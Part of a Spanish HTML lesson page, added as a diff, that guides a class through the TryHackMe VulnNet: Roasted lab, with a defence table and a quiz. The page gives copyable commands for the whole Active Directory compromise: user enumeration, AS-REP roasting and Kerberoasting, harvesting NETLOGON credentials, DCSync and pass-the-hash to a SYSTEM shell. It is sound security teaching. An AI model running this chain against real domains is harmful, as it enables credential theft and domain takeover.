+  <h3>Paso a paso (guion del docente)</h3>
+  <div class="callout warn">
+    <div class="callout-label">// Antes de empezar</div>
+    VPN de TryHackMe conectada (<code>sudo openvpn usuario.ovpn</code>, verifica <code>ip a show tun0</code>) · máquina desplegada (tarda hasta ~6 min en arrancar) · <code>export IP=10.x.x.x</code> · <code>echo "$IP vulnnet-rst.local" | sudo tee -a /etc/hosts</code> · Kerberos exige la hora sincronizada: <code>sudo ntpdate $IP</code> si ves <code>KRB_AP_ERR_SKEW</code>.
+  </div>
+  <div id="steps"></div>
+</section>
+
+<section id="defensa">
+  <h3>¿Qué lo habría evitado? (para el informe)</h3>
+  <div class="scroll"><table class="stack">
+    <thead><tr><th>Paso</th><th>Fallo</th><th>Control que lo corta</th><th>Evento que lo delata</th></tr></thead>
+    <tbody>
+      <tr><td>2–3</td><td>Shares y RPC accesibles como anónimo/guest</td><td>Deshabilitar guest, restringir acceso anónimo (RestrictAnonymous), revisar permisos de shares</td><td>4624 con logon type 3 y cuenta ANONYMOUS / Guest</td></tr>
+      <tr><td>4</td><td>Cuenta sin preautenticación + clave en rockyou</td><td>Quitar <code>DONT_REQ_PREAUTH</code>; política de contraseñas larga y filtro de contraseñas comunes</td><td>4768 con preauth tipo 0</td></tr>
+      <tr><td>5</td><td>Cuenta de servicio con SPN y contraseña débil</td><td>gMSA o contraseñas de 25+ caracteres; forzar AES</td><td>4769 con cifrado RC4 (0x17)</td></tr>
+      <tr><td>6</td><td>Contraseña de admin en claro en un script de NETLOGON</td><td>Nunca credenciales en scripts; revisar SYSVOL/NETLOGON periódicamente</td><td>5145 (acceso a archivo compartido)</td></tr>
+      <tr><td>7</td><td>Cuenta de “helpdesk” dentro de Domain Admins</td><td>Mínimo privilegio, modelo por niveles, cuentas admin separadas</td><td>4662 (replicación) desde un equipo que no es DC</td></tr>
+      <tr><td>8</td><td>Autenticación NTLM con hash robado</td><td>Protected Users, LAPS, deshabilitar NTLM donde se pueda, Credential Guard</td><td>4624 logon type 3 con NTLM para cuentas privilegiadas</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section id="quiz">
+  <h3>Quiz de cierre</h3>
+  <div class="quiz" id="quizBox"></div>
+</section>
+
+<section id="tarea">
+  <h3>Tarea y material</h3>
+  <div class="grid-2">
+    <div class="card" style="border-top:3px solid var(--accent)"><span class="k">TAREA</span><h4>Attacktive Directory</h4><p>Hagan solos la máquina <strong>Attacktive Directory</strong> de TryHackMe (tryhackme.com/room/attacktivedirectory). Repite la cadena de hoy con otras herramientas: kerbrute para enumerar usuarios, AS-REP roasting, credenciales en un share SMB, DCSync con una cuenta de backup y Pass-the-Hash. Entreguen la bitácora con hora.</p></div>
+    <div class="card" style="border-top:3px solid var(--accent4)"><span class="k">REPASO</span><h4>Base Cero</h4><p>Módulos 12 (Active Directory) y 13 (AD avanzado): Kerberos y NTLM paso a paso, los 12 ataques con comandos y el decodificador de <code>userAccountControl</code>.</p></div>
+  </div>
+  <p><strong>Writeups</strong> (para después, no antes):</p>
+  <ul class="l">
+    <li>VulnNet: Roasted — <a href="https://www.aldeid.com/wiki/TryHackMe-VulnNet-Roasted">aldeid</a> · <a href="https://fr4nsec.github.io/vulnnet-roasted">fr4nsec</a> · <a href="https://infosecwriteups.com/thm-writeup-vulnnet-roasted-8f4e18314ca7">InfoSec Write-ups</a></li>
+    <li>Attacktive Directory — <a href="https://natanods.github.io/writeups/attacktive-directory/">natanods</a> · <a href="https://nisforrnicholas.github.io/tryhackme/attacktive_directory">nisforrnicholas</a></li>
+  </ul>
+</section>
+
+</main>
+<footer>// CLASE FINAL — AD EN VIVO // VULNNET: ROASTED // SENATI DC05 // BRIAN DEXTRE 2026 //</footer>
+</div>
+<script>
+{
+const $=(s,r=document)=>r.querySelector(s),$$=(s,r=document)=>[...r.querySelectorAll(s)];
+const esc=s=>String(s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const STEPS=[
+ {t:'Reconocimiento: ¿esto es un DC?',c:'Fingerprint del controlador de dominio',
+  cmd:`sudo nmap -p- --min-rate 5000 -n -Pn $IP -oA ports
+sudo nmap -sC -sV -p 53,88,135,139,389,445,464,636,3268,3269,5985 -Pn $IP -oA detalle`,
+  exp:'53 DNS · 88 Kerberos · 135 RPC · 139/445 SMB · 389/636 LDAP · 464 kpasswd · 3268/3269 Global Catalog · 5985 WinRM. Los scripts de nmap revelan el dominio: vulnnet-rst.local.',
+  why:'Ningún servidor normal tiene Kerberos (88) + LDAP (389) + Global Catalog (3268) juntos: eso es un controlador de dominio. El 5985 abierto nos dice desde ya que, si conseguimos credenciales de alguien en Remote Management Users, entraremos con evil-winrm.',
+  ask:'¿Por qué usamos -Pn contra un Windows?'},
+ {t:'SMB sin credenciales',c:'Sesión nula / cuenta guest',
+  cmd:`smbclient -L //$IP -N
+smbmap -H $IP -u anonymous
+nxc smb $IP -u 'guest' -p '' --shares
+smbclient //$IP/VulnNet-Business-Anonymous -N   →   mget *
+smbclient //$IP/VulnNet-Enterprise-Anonymous -N →   mget *`,
+  exp:'Dos shares legibles sin contraseña (VulnNet-Business-Anonymous, VulnNet-Enterprise-Anonymous) e IPC$ con lectura. Los .txt hablan de empleados: nombres reales que se parecen a usuarios.',
+  why:'Los permisos de los shares permiten lectura a anónimos/guest. Los archivos no tienen contraseñas, pero dan contexto (OSINT interno): nombres de personas y cargos. Lo importante es IPC$: con lectura ahí podemos hablar RPC con el DC.',
+  ask:'Si los .txt no tienen contraseñas, ¿por qué nos sirven?'},
+ {t:'RID cycling: la lista de usuarios',c:'SID y RID correlativos',
+  cmd:`impacket-lookupsid anonymous@$IP -no-pass | tee sids.txt
+grep SidTypeUser sids.txt | awk '{print $2}' | cut -d '\\' -f2 > users.txt
+cat users.txt`,
+  exp:'Administrator, Guest, krbtgt, enterprise-core-vn, a-whitehat, t-skid, j-goldenhand, j-leet (más el equipo WIN-…$ como SidTypeUser si no se filtra).',
+  why:'lookupsid toma el SID del dominio y pregunta por los RID 500, 501… 1100, 1101… uno por uno. Como el DC responde a la sesión anónima, nos da todos los nombres. Ahora tenemos lo que necesitan los ataques de Kerberos: una lista de usuarios válidos.',
+  ask:'¿Por qué krbtgt aparece en la lista y qué RID tiene?'},
+ {t:'AS-REP Roasting → primer usuario',c:'Preautenticación Kerberos desactivada',
+  cmd:`impacket-GetNPUsers vulnnet-rst.local/ -usersfile users.txt -no-pass -dc-ip $IP -format hashcat -outputfile asrep.hash
+cat asrep.hash        # $krb5asrep$23$t-skid@VULNNET-RST.LOCAL:...
+hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt`,
+  exp:'Solo t-skid devuelve hash (los demás: “doesn\'t have UF_DONT_REQUIRE_PREAUTH set”). hashcat la crackea con rockyou en segundos.',
+  why:'No mandamos ninguna contraseña: pedimos un AS-REP en nombre de cada usuario. El KDC solo responde a las cuentas sin preauth, y parte de esa respuesta va cifrada con el hash del usuario (RC4 = etype 23). Ese pedazo se crackea offline, sin bloquear la cuenta ni tocar el DC de nuevo.',
+  ask:'¿Por qué este ataque no genera eventos 4625 de login fallido?'},
+ {t:'Kerberoasting → bandera de usuario',c:'SPN y tickets de servicio',
+  cmd:`impacket-GetUserSPNs vulnnet-rst.local/t-skid:'CLAVE_TSKID' -dc-ip $IP            # listar SPN
+impacket-GetUserSPNs vulnnet-rst.local/t-skid:'CLAVE_TSKID' -dc-ip $IP -request -outputfile tgs.hash
+hashcat -m 13100 tgs.hash /usr/share/wordlists/rockyou.txt
+evil-winrm -i $IP -u enterprise-core-vn -p 'CLAVE_ENTERPRISE'
+*Evil-WinRM* PS> type C:\\Users\\enterprise-core-vn\\Desktop\\user.txt`,
+  exp:'La cuenta enterprise-core-vn tiene un SPN (CIFS/vulnnet-rst.local). Su TGS se crackea con rockyou. Con evil-winrm entramos y leemos user.txt.',
+  why:'Ahora ya somos un usuario del dominio (t-skid), y cualquier usuario puede pedir un ticket para cualquier SPN. El ticket va cifrado con el hash de enterprise-core-vn → crackeo offline. Entramos por WinRM porque esa cuenta está en Remote Management Users.',
+  ask:'¿Qué diferencia hay entre el hash de AS-REP (18200) y el de TGS (13100)? ¿Con el hash de quién está cifrado cada uno?'},
+ {t:'NETLOGON: la contraseña olvidada',c:'SYSVOL/NETLOGON legibles por todo el dominio',
+  cmd:`nxc smb $IP -u t-skid -p 'CLAVE_TSKID' --shares       # ahora NETLOGON y SYSVOL: READ
+smbclient //$IP/NETLOGON -U 'vulnnet-rst.local/t-skid'
+smb: \\> ls
+smb: \\> get ResetPassword.vbs
+cat ResetPassword.vbs                                      # strUserNTName / strPassword`,
+  exp:'Un script VBS de “reseteo de contraseña” con el usuario a-whitehat y su contraseña escritos en claro.',
+  why:'NETLOGON es un share que todos los usuarios autenticados pueden leer, porque los equipos sacan de ahí sus scripts de inicio. El administrador dejó un script con credenciales dentro. Es el mismo problema que GPP (cpassword): secretos en un lugar que lee todo el dominio. Ojo: esto se podía hacer desde el paso 4, sin Kerberoasting.',
+  ask:'¿Por qué con la sesión anónima no podíamos leer NETLOGON y con t-skid sí?'},
+ {t:'¿Quién es a-whitehat? → DCSync',c:'Domain Admins y replicación',
+  cmd:`nxc smb $IP -u a-whitehat -p 'CLAVE_WHITEHAT'            # (Pwn3d!) = admin
+evil-winrm -i $IP -u a-whitehat -p 'CLAVE_WHITEHAT'
+*Evil-WinRM* PS> whoami /groups | findstr /i admins     # VULNNET-RST\\Domain Admins
+impacket-secretsdump vulnnet-rst.local/a-whitehat:'CLAVE_WHITEHAT'@$IP -just-dc`,
+  exp:'a-whitehat es Domain Admin. secretsdump usa DRSUAPI y devuelve usuario:RID:LM:NT de todo el dominio, incluidos Administrator y krbtgt.',
+  why:'Una cuenta “de helpdesk” metida en Domain Admins tiene los derechos de replicación. secretsdump se presenta como un DC y pide “sincronízame los secretos”: el DC entrega NTDS.dit por la red, sin tocar su disco. En este punto el dominio está comprometido.',
+  ask:'Con el hash de krbtgt que acabamos de obtener, ¿qué ataque de persistencia podríamos hacer?'},
+ {t:'Pass-the-Hash → bandera de sistema',c:'NTLM con el hash, sin contraseña',
+  cmd:`evil-winrm -i $IP -u Administrator -H 'HASH_NT_ADMINISTRATOR'
+*Evil-WinRM* PS> type C:\\Users\\Administrator\\Desktop\\system.txt
+nxc smb $IP -u Administrator -H 'HASH_NT_ADMINISTRATOR'       # (Pwn3d!)
+impacket-psexec -hashes :HASH_NT_ADMINISTRATOR vulnnet-rst.local/Administrator@$IP   # shell como SYSTEM`,
+  exp:'Entramos como Administrator sin conocer su contraseña y leemos system.txt. Con psexec, además, una shell como NT AUTHORITY\\SYSTEM.',
+  why:'NTLM nunca necesita la contraseña, solo el hash NT para responder el challenge. Por eso no se crackea: se usa tal cual. Es el mismo motivo por el que LAPS y Protected Users son tan importantes.',
+  ask:'¿Por qué no usamos la parte aad3b435… del hash?'}
+];
+$('#steps').innerHTML=STEPS.map((s,i)=>`<details class="stepbox" ${i===0?'open':''} id="paso${i+1}">
+  <summary><span class="step-num">${String(i+1).padStart(2,'0')}</span><span><strong>${esc(s.t)}</strong><br><span class="badge c">${esc(s.c)}</span></span></summary>
+  <div class="code-wrap"><div class="code-header"><div class="code-dots"><span></span><span></span><span></span></div><div class="code-title">Comandos</div><button class="copy-btn">COPY</button></div><pre>${esc(s.cmd).replace(/(#[^\n]*)/g,'<span class="gr">$1</span>')}</pre></div>
+  <div class="grid-2" style="margin:12px 0"><div class="card"><span class="k" style="color:var(--accent3)">QUÉ ESPERAMOS VER</span><p>${esc(s.exp)}</p></div><div class="card"><span class="k">POR QUÉ FUNCIONA</span><p>${esc(s.why)}</p></div></div>
+  <div class="callout info" style="margin:0"><div class="callout-label">// Pregunta a la clase</div>${esc(s.ask)}</div>
+</details>`).join('');
+
+const CH=[[1,'nmap','DC identificado'],[2,'SMB guest','IPC$ legible'],[3,'RID cycling','usuarios'],[4,'AS-REP','t-skid'],[5,'Kerberoast','enterprise-core-vn · user.txt'],[6,'NETLOGON','a-whitehat'],[7,'DCSync','todos los hashes'],[8,'PtH','Administrator · system.txt']];
+const ch=$('#chain'),co=$('#chainOut');
+ch.innerHTML=CH.map(([n,t,g],i)=>`<button class="link" data-i="${i}"><span class="ln">${String(n).padStart(2,'0')}</span><span class="lt">${esc(t)}</span><span class="lg">${esc(g)}</span></button>`).join('');
+const pick=i=>{$$('.link',ch).forEach((b,j)=>b.classList.toggle('on',j===i));const s=STEPS[i];co.innerHTML=`<span class="k">PASO ${i+1} · ${esc(s.c)}</span><h4>${esc(s.t)}</h4><p>${esc(s.why)}</p><p style="margin-top:10px"><a href="#paso${i+1}" data-open="${i+1}">Ver comandos del paso ${i+1} ↓</a></p>`};
+ch.addEventListener('click',e=>{const b=e.target.closest('.link');if(b)pick(+b.dataset.i)});
+document.addEventListener('click',e=>{const a=e.target.closest('[data-open]');if(a){const d=document.getElementById('paso'+a.dataset.open);if(d)d.open=true}
+  const c=e.target.closest('.copy-btn');if(c){const pre=c.closest('.code-wrap').querySelector('pre');try{navigator.clipboard.writeText(pre.innerText).then(()=>{c.textContent='✓ OK';setTimeout(()=>c.textContent='COPY',1400)},()=>{})}catch(x){}}});
+pick(0);
+
+const Q=[
+ {q:'¿Qué nos permitió obtener la lista de usuarios sin credenciales?',o:['Kerberoasting','RID cycling con lookupsid sobre una sesión anónima','DCSync','Pass-the-Hash'],a:1,e:'El DC respondía consultas RPC por IPC$ sin autenticación, y los RID son correlativos.'},
+ {q:'¿Por qué t-skid fue vulnerable a AS-REP Roasting?',o:['Tenía un SPN','Tenía la preautenticación Kerberos desactivada','Era Domain Admin','Su contraseña estaba en NETLOGON'],a:1,e:'Sin preauth, el KDC entrega el AS-REP cifrado con su hash a cualquiera.'},
+ {q:'El ticket de Kerberoasting de enterprise-core-vn está cifrado con el hash de…',o:['t-skid','krbtgt','enterprise-core-vn (la cuenta del servicio)','Administrator'],a:2,e:'El TGS va cifrado con la llave de la cuenta dueña del SPN.'},
+ {q:'¿Qué permiso hizo posible secretsdump con a-whitehat?',o:['Remote Desktop Users','Los derechos de replicación de Domain Admins (DCSync)','Lectura de NETLOGON','SeImpersonatePrivilege'],a:1,e:'secretsdump usó DRSUAPI: se hizo pasar por un DC.'},
+ {q:'¿Por qué no hizo falta crackear el hash de Administrator?',o:['Porque estaba vacío','Porque NTLM acepta el hash para autenticarse (Pass-the-Hash)','Porque evil-winrm lo descifra','Porque era MD5'],a:1,e:'El hash NT es suficiente para responder el challenge NTLM.'},
+ {q:'¿Qué control habría evitado el paso de NETLOGON?',o:['Un WAF','No dejar credenciales en scripts y revisar SYSVOL/NETLOGON','Cambiar el puerto 445','Deshabilitar DNS'],a:1,e:'NETLOGON es legible por todo el dominio: no es lugar para secretos.'}
+];
+const shuf=a=>{a=[...a];for(let i=a.length-1;i>0;i--){const j=Math.floor(Math.random()*(i+1));[a[i],a[j]]=[a[j],a[i]]}return a};
+const qb=$('#quizBox');let ok=0;
+qb.innerHTML=`<div class="quiz-h">¿Entendiste la cadena?</div><div class="quiz-s">// <span class="qscore">0 / ${Q.length}</span> correctas</div>`+Q.map((q,i)=>`<div class="qq" data-i="${i}"><div class="qq-t"><strong style="color:var(--accent)">${i+1}.</strong> ${esc(q.q)}</div><div class="qq-o">${shuf(q.o.map((o,j)=>[o,j])).map(([o,j])=>`<button class="qo" data-j="${j}">${esc(o)}</button>`).join('')}</div><div class="qx">${esc(q.e)}</div></div>`).join('');
+qb.addEventListener('click',e=>{const b=e.target.closest('.qo');if(!b||b.disabled)return;const qq=b.closest('.qq'),q=Q[+qq.dataset.i];
+  $$('.qo',qq).forEach(x=>{x.disabled=true;if(+x.dataset.j===q.a)x.classList.add('ok')});if(+b.dataset.j!==q.a)b.classList.add('ko');else ok++;
+  $('.qx',qq).classList.add('show');$('.qscore',qb).textContent=ok+' / '+Q.length});
+}
+
+</script>
+</body></html>
